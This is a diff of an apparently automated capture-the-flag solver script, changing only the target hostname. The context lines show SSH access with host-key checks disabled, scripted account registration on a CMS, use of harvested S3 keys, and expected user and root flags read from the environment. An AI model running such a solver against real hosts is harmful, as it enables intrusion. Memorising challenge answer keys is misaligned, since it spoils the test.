@@ -14,7 +14,7 @@ import requests
 from bs4 import BeautifulSoup
 from botocore.config import Config
 
-TARGET = os.environ.get("TARGET_URL", "http://facts.htb")
+TARGET = os.environ.get("TARGET_URL", "http://facts.trytopwn.test")
 EXPECTED_CMS_ADMIN = os.environ["EXPECTED_CMS_ADMIN_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
@@ -46,7 +46,7 @@ def ssh(command: str, key_path: pathlib.Path) -> subprocess.CompletedProcess[str
             "-o", "UserKnownHostsFile=/dev/null",
             "-o", "LogLevel=ERROR",
             "-o", "ConnectTimeout=8",
-            "trivia@facts.htb",
+            "trivia@facts.trytopwn.test",
             command,
         ],
         check=True,
@@ -77,7 +77,7 @@ def main() -> None:
             "authenticity_token": token,
             "user[first_name]": "TTP",
             "user[last_name]": "Player",
-            "user[email]": username + "@facts.htb",
+            "user[email]": username + "@facts.trytopwn.test",
             "user[username]": username,
             "user[password]": password,
             "user[password_confirmation]": password,
@@ -151,7 +151,7 @@ def main() -> None:
             "authenticity_token": ordinary_token,
             "user[first_name]": "Ordinary",
             "user[last_name]": "Reader",
-            "user[email]": ordinary_username + "@facts.htb",
+            "user[email]": ordinary_username + "@facts.trytopwn.test",
             "user[username]": ordinary_username,
             "user[password]": ordinary_password,
             "user[password_confirmation]": ordinary_password,
@@ -186,7 +186,7 @@ def main() -> None:
 
     s3 = boto3.client(
         "s3",
-        endpoint_url="http://facts.htb:54321",
+        endpoint_url="http://facts.trytopwn.test:54321",
         region_name="us-east-1",
         aws_access_key_id=access_key,
         aws_secret_access_key=secret_key,
